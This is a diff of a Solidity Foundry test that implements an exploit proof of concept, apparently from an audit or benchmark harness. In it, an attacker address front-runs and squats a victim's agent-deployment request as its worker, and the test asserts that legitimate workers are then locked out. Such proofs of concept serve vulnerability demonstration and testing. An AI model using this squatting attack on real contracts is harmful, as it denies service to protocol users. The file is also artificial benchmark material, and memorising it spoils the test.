@@ -1,71 +1,73 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
+
 import "./ExhibitHarness.sol";
-
-contract SimpleNFT_213_L04_r1 {
-    mapping(uint256 => address) public ownerOf;
-
-    function mint(address to, uint256 id) external {
-        ownerOf[id] = to;
-    }
-}
+import "../MockERC20.sol";
 
 contract Exploit_213_L04_r1 is ExhibitHarness {
-    SimpleNFT_213_L04_r1 internal nft;
+    address internal victim = address(0xBEEF);
+    address internal attacker = address(0xCAFE);
+    address internal worker = address(0x4d6585D89F889F29f77fd7Dd71864269BA1B31df);
 
-    function _setupUser(address user, uint256 tokenId) internal {
-        nft.mint(user, tokenId);
-        blueprint.addWhitelistAddress(user);
+    bytes32 internal p1 = bytes32(uint256(1));
+    bytes32 internal p2 = bytes32(uint256(2));
+    bytes32 internal req1;
+    bytes32 internal req2;
+
+    function _setup() private {
+        blueprint.addPaymentAddress(address(mockToken));
+        blueprint.setCreateAgentTokenCost(address(mockToken), 100e18);
+        blueprint.setUpdateCreateAgentTokenCost(address(mockToken), 0);
+
+        mockToken.mint(victim, 1000e18);
+        vm.prank(victim);
+        mockToken.approve(address(blueprint), type(uint256).max);
     }
 
-    function _createWhitelistRequest(
-        address user,
-        bytes32 pid,
-        uint256 tokenId,
-        string memory proposal,
-        string memory url
-    ) internal returns (bytes32 req) {
-        vm.prank(user);
-        req = blueprint.createAgentWithWhitelistUsers(pid, proposal, address(0), url, tokenId);
-    }
-
-    function _probeSubmit(address worker, bytes32 pid, bytes32 req) internal returns (bool) {
-        bytes memory data = abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", pid, req);
-        vm.prank(worker);
-        return _probe("submitDeploymentRequest", address(blueprint), data);
+    function _createRequests() private {
+        vm.startPrank(victim);
+        req1 = blueprint.createAgentWithToken(p1, "proposal1", address(0), "server", address(mockToken));
+        req2 = blueprint.createAgentWithToken(p2, "proposal2", address(0), "server", address(mockToken));
+        vm.stopPrank();
     }
 
     function exploit() internal override {
         _impact("token_decimals", 18);
-
-        address victim = address(0x1111);
-        address victim2 = address(0x2222);
-        address attacker = address(0xA77AC);
-        address legitWorker = address(0xB0B);
-        address legitWorker2 = address(0xB0B2);
+        _impact("cond_front_run", 1);
 
         _victim(victim);
         _attacker(attacker);
+        _protocol(address(blueprint));
+        _measureToken(address(mockToken));
 
-        nft = new SimpleNFT_213_L04_r1();
-        blueprint.setNFTContractAddress(address(nft));
+        _setup();
+        _createRequests();
 
-        _setupUser(victim, 1);
-        _setupUser(victim2, 2);
-
-        bytes32 pid1 = bytes32(uint256(0x1001));
-        bytes32 pid2 = bytes32(uint256(0x1002));
-
-        bytes32 req1 = _createWhitelistRequest(victim, pid1, 1, "proposal1", "https://server1");
-        bytes32 req2 = _createWhitelistRequest(victim2, pid2, 2, "proposal2", "https://server2");
-
-        bool okBefore = _probeSubmit(legitWorker, pid2, req2);
+        // Before: legitimate worker picks up req1.
+        vm.startPrank(worker);
+        bool okBefore = _probe(
+            "workerSubmit",
+            address(blueprint),
+            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", p1, req1)
+        );
+        vm.stopPrank();
         assertTrue(okBefore, "before probe failed");
 
+        // Attack: attacker squats req2 as worker and never deploys.
         vm.prank(attacker);
-        blueprint.submitDeploymentRequest(pid1, req1);
+        blueprint.submitDeploymentRequest(p2, req2);
 
-        bool okAfter = _probeSubmit(legitWorker2, pid1, req1);
-        assertFalse(okAfter, "after probe succeeded");
+        (, address deployWorker) = blueprint.requestDeploymentStatus(req2);
+        assertEq(deployWorker, attacker, "attacker not assigned as worker");
+
+        // After: legitimate worker cannot pick up the fresh squatted req2.
+        vm.startPrank(worker);
+        bool okAfter = _probe(
+            "workerSubmit",
+            address(blueprint),
+            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", p2, req2)
+        );
+        vm.stopPrank();
+        assertFalse(okAfter, "after probe succeeded - no DoS");
     }
 }
